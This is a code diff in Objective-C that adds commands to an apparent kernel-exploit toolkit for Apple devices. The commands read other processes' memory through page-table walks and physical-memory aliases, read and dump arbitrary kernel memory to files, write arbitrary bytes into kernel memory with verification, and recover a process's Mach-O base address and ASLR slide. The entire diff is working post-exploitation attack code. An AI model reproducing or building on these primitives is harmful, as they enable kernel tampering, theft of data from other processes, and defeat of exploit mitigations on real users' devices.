@@ -3719,6 +3719,197 @@ NSString *TCReconRunBatch(TCKernel *kernel, NSString *cmdText, NSString *docsDir
             [out appendFormat:@"FLS n=%lu file=%@ err=%@\n",
                 (unsigned long)ents.count, name,
                 le.localizedDescription ?: @"none"];
+        } else if ([op isEqualToString:@"UH"] && tok.count >= 4) {
+            TCProcessInfo *pi = EPReconFindProcess(tok[1]);
+            uint64_t va = EPReconParseHex(tok[2]);
+            uint64_t size = EPReconParseHex(tok[3]);
+            if (size > 2048) size = 2048;
+            uint64_t map = 0, pmap = 0;
+            if (!pi || !EPReconProcMap(kernel, pi, &map, &pmap)) {
+                [out appendFormat:@"ERR UH proc=%@ map unavailable\n", tok[1]];
+            } else {
+                uint8_t *buf = calloc(1, (size_t)size);
+                if (!buf) {
+                    [out appendString:@"ERR UH alloc\n"];
+                } else {
+                    BOOL ok = YES;
+                    uint64_t done = 0;
+                    while (done < size) {
+                        uint64_t cur = va + done;
+                        uint64_t page = cur & ~0x3fffULL;
+                        size_t off = (size_t)(cur & 0x3fffULL);
+                        size_t chunk = 0x4000 - off;
+                        if ((uint64_t)chunk > size - done)
+                            chunk = (size_t)(size - done);
+                        uint64_t pa = 0, leaf = 0;
+                        if (!EPReconUserVAToPA(kernel, pmap, page, &pa, &leaf)) {
+                            ok = NO;
+                            break;
+                        }
+                        uint64_t alias = EPPhysToVA(kernel, pa & ~0x3fffULL);
+                        if (!alias || !EPRead(kernel, alias + off,
+                                              buf + done, chunk)) {
+                            ok = NO;
+                            break;
+                        }
+                        done += chunk;
+                    }
+                    NSMutableString *hex = [NSMutableString string];
+                    if (ok) {
+                        for (uint64_t k = 0; k < size; ++k)
+                            [hex appendFormat:@"%02x", buf[k]];
+                    }
+                    [out appendFormat:@"UH va=0x%llx size=0x%llx ok=%d data=%@\n",
+                        (unsigned long long)va, (unsigned long long)size,
+                        ok, ok ? hex : @"-"];
+                    free(buf);
+                }
+            }
+        } else if ([op isEqualToString:@"KH"] && tok.count >= 3) {
+            uint64_t va = EPReconParseHex(tok[1]);
+            uint64_t size = EPReconParseHex(tok[2]);
+            if (size > 4096) size = 4096;
+            uint8_t *buf = calloc(1, (size_t)size);
+            if (!buf) {
+                [out appendString:@"ERR KH alloc\n"];
+            } else {
+                BOOL ok = EPRead(kernel, va, buf, (size_t)size);
+                NSMutableString *hex = [NSMutableString string];
+                if (ok) {
+                    for (uint64_t k = 0; k < size; ++k)
+                        [hex appendFormat:@"%02x", buf[k]];
+                }
+                [out appendFormat:@"KH va=0x%llx size=0x%llx ok=%d data=%@\n",
+                    (unsigned long long)va, (unsigned long long)size,
+                    ok, ok ? hex : @"-"];
+                free(buf);
+            }
+        } else if ([op isEqualToString:@"KPTE"] && tok.count >= 2) {
+            uint64_t va = EPReconParseHex(tok[1]);
+            uint64_t pte = 0;
+            BOOL ok = EPKernelLeafInfo(kernel, va, &pte);
+            [out appendFormat:@"KPTE va=0x%llx ok=%d pte=0x%llx ap2ro=%d\n",
+                (unsigned long long)va, ok, (unsigned long long)pte,
+                ok ? (int)((pte >> 7) & 1) : -1];
+        } else if ([op isEqualToString:@"KR"] && tok.count >= 4) {
+            uint64_t va = EPReconParseHex(tok[1]);
+            uint64_t size = EPReconParseHex(tok[2]);
+            NSString *name = tok[3].lastPathComponent;
+            NSString *path = [docsDir stringByAppendingPathComponent:name];
+            if (size == 0 || size > (64ULL << 20)) {
+                [out appendString:@"ERR KR size out of range\n"];
+            } else {
+                NSMutableData *data = [NSMutableData dataWithLength:(NSUInteger)size];
+                uint8_t *buf = data.mutableBytes;
+                uint64_t done = 0;
+                uint64_t chunks = 0;
+                BOOL ok = YES;
+                while (done < size) {
+                    size_t chunk = 0x4000;
+                    if ((uint64_t)chunk > size - done)
+                        chunk = (size_t)(size - done);
+                    if (!EPRead(kernel, va + done, buf + done, chunk)) {
+                        ok = NO;
+                        break;
+                    }
+                    done += chunk;
+                    chunks++;
+                }
+                BOOL w = ok && [data writeToFile:path atomically:YES];
+                [out appendFormat:@"KR va=0x%llx size=0x%llx ok=%d chunks=%llu write=%d file=%@\n",
+                    (unsigned long long)va, (unsigned long long)size, ok,
+                    (unsigned long long)chunks, w, name];
+            }
+        } else if ([op isEqualToString:@"KW"] && tok.count >= 3) {
+            uint64_t va = EPReconParseHex(tok[1]);
+            NSString *hex = tok[2];
+            if ([hex hasPrefix:@"0x"] || [hex hasPrefix:@"0X"])
+                hex = [hex substringFromIndex:2];
+            NSMutableData *bytes = [NSMutableData data];
+            BOOL okHex = hex.length > 0 && (hex.length % 2) == 0 &&
+                hex.length <= 8192;
+            for (NSUInteger i = 0; okHex && i + 1 < hex.length; i += 2) {
+                unsigned int v = 0;
+                NSString *pair = [hex substringWithRange:NSMakeRange(i, 2)];
+                if (![[NSScanner scannerWithString:pair] scanHexInt:&v]) {
+                    okHex = NO;
+                    break;
+                }
+                uint8_t b = (uint8_t)v;
+                [bytes appendBytes:&b length:1];
+            }
+            uint64_t pte = 0;
+            BOOL pteOK = EPKernelLeafInfo(kernel, va, &pte);
+            BOOL pteRO = pteOK && ((pte >> 7) & 1);
+            if (!okHex) {
+                [out appendString:@"ERR KW bad hex\n"];
+            } else if (!pteOK) {
+                [out appendString:@"ERR KW pte lookup failed\n"];
+            } else if (pteRO) {
+                [out appendFormat:@"ERR KW page read-only pte=0x%llx\n",
+                    (unsigned long long)pte];
+            } else {
+                BOOL w = [kernel writeBuffer:va input:bytes.bytes
+                                        size:bytes.length];
+                uint8_t verify[32] = {0};
+                size_t vlen = bytes.length < sizeof(verify) ?
+                    bytes.length : sizeof(verify);
+                BOOL r = EPRead(kernel, va, verify, vlen);
+                BOOL match = r && memcmp(verify, bytes.bytes, vlen) == 0;
+                [out appendFormat:@"KW va=0x%llx len=0x%lx wrote=%d read=%d match=%d\n",
+                    (unsigned long long)va, (unsigned long)bytes.length,
+                    w, r, match];
+            }
+        } else if ([op isEqualToString:@"BASE"] && tok.count >= 2) {
+            TCProcessInfo *pi = EPReconFindProcess(tok[1]);
+            uint64_t map = 0, pmap = 0;
+            if (!pi || !EPReconProcMap(kernel, pi, &map, &pmap)) {
+                [out appendFormat:@"ERR BASE proc=%@ unavailable\n", tok[1]];
+            } else {
+                uint64_t h0 = 0;
+                (void)EPRead(kernel, map, &h0, 8);
+                uint64_t entry = EPNormalizePointer(h0);
+                BOOL found = NO;
+                for (int i = 0; i < 300 && EPIsValidKernelVA(entry) &&
+                     entry != map && (entry & 7) == 0; ++i) {
+                    uint64_t raw[5] = {0};
+                    if (!EPRead(kernel, entry, raw, 0x28)) break;
+                    uint64_t nextRaw = raw[1], start = raw[2], end = raw[3];
+                    uint64_t flagsWord = 0;
+                    if (!EPRead(kernel, entry + 0x38, &flagsWord, 8)) break;
+                    uint32_t prot = ((uint32_t)flagsWord & 0x70) >> 4;
+                    if (start >= end || end > 0x100000000000ULL) break;
+                    if (prot & 4) {
+                        uint8_t m[4] = {0};
+                        uint64_t page = start & ~0x3fffULL;
+                        uint64_t pa = 0, leaf = 0;
+                        if (EPReconUserVAToPA(kernel, pmap, page, &pa, &leaf)) {
+                            uint64_t alias = EPPhysToVA(kernel, pa & ~0x3fffULL);
+                            if (alias && EPRead(kernel, alias + (start & 0x3fffULL),
+                                                m, 4)) {
+                                uint32_t magic = 0;
+                                memcpy(&magic, m, 4);
+                                if (magic == 0xfeedfacf) {
+                                    uint64_t slide = start - 0x100000000ULL;
+                                    [out appendFormat:@"BASE %@ pid=%d base=0x%llx slide=0x%llx\n",
+                                        pi.name ?: @"?", pi.pid,
+                                        (unsigned long long)start,
+                                        (unsigned long long)slide];
+                                    found = YES;
+                                    break;
+                                }
+                            }
+                        }
+                    }
+                    uint64_t next = EPNormalizePointer(nextRaw);
+                    if (!EPIsValidKernelVA(next) || next == entry ||
+                        next == map || (next & 7) != 0)
+                        break;
+                    entry = next;
+                }
+                if (!found)
+                    [out appendFormat:@"ERR BASE %@ Mach-O not found\n", tok[1]];
+            }
         } else {
             [out appendFormat:@"ERR unknown/malformed: %@\n", line];
         }
